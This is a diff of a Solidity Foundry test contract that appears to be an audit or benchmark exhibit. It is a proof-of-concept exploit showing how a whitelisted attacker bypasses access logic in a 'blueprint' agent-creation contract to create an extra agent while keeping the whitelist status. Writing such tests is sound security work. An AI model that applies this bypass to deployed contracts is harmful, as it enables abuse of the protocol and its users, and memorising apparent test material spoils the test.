@@ -1,58 +1,50 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 import "../MockERC721.sol";
 
 contract Exploit_96_L02_r1 is ExhibitHarness {
-    uint256 private constant PK = 0xA11CE;
+    MockERC721 private nft;
+    address private attacker = address(0xB0B);
 
     function exploit() internal override {
         _impact("token_decimals", 18);
+        _attacker(attacker);
 
-        address signer = vm.addr(PK);
-        _attacker(signer);
-        _protocol(address(blueprint));
-
-        MockERC721 nft = new MockERC721();
+        nft = new MockERC721();
         blueprint.setNFTContractAddress(address(nft));
-        blueprint.addWhitelistAddress(signer);
-        nft.mint(signer, 1);
-        nft.mint(signer, 2);
+        blueprint.addWhitelistAddress(attacker);
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
 
-        string memory prop = "proposal";
-        string memory url = "app.crestal.network";
+        nft.mint(attacker, 1);
+        mockToken.mint(attacker, 1000e18);
 
-        bool ok1 = _submitSigPath(bytes32(uint256(1)), prop, url, 1, "whitelistedSignerSigPath1");
-        assertTrue(ok1, "first sig path call failed");
-        assertEq(uint8(blueprint.whitelistUsers(signer)), 1, "whitelist status changed after sig path");
+        vm.prank(attacker);
+        mockToken.approve(address(blueprint), 100e18);
 
-        bool ok2 = _submitSigPath(bytes32(uint256(2)), prop, url, 2, "whitelistedSignerSigPath2");
-        assertTrue(ok2, "second sig path call failed");
-        assertEq(uint8(blueprint.nftTokenIdMap(1)), 2, "token 1 not pickup");
-        assertEq(uint8(blueprint.nftTokenIdMap(2)), 2, "token 2 not pickup");
-    }
+        bytes32 p1 = keccak256("whitelist-project");
+        bytes32 p2 = keccak256("token-bypass-project");
 
-    function _submitSigPath(
-        bytes32 projectId,
-        string memory prop,
-        string memory url,
-        uint256 tokenId,
-        string memory label
-    ) private returns (bool) {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId, prop, url);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(PK, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
+        vm.prank(attacker);
+        blueprint.createAgentWithWhitelistUsers(p1, "proposal1", address(0), "url1", 1);
+        assertEq(uint256(blueprint.whitelistUsers(attacker)), 2, "whitelist status not Pickup");
 
         bytes memory data = abi.encodeWithSelector(
-            bytes4(keccak256("createAgentWithSigWithNFT(bytes32,string,address,string,bytes,uint256)")),
-            projectId,
-            prop,
+            blueprint.createAgentWithToken.selector,
+            p2,
+            "proposal2",
             address(0),
-            url,
-            sig,
-            tokenId
+            "url2",
+            address(mockToken)
         );
 
-        return _bypass(label, address(blueprint), data);
+        bool ok = _bypass("whitelistedPickupCreatesAgentWithToken", address(blueprint), data);
+        assertTrue(ok, "bypass failed");
+
+        assertEq(blueprint.getLatestUserProjectID(attacker), p2, "second agent not created");
+        assertEq(uint256(blueprint.whitelistUsers(attacker)), 2, "whitelist status changed unexpectedly");
     }
 }
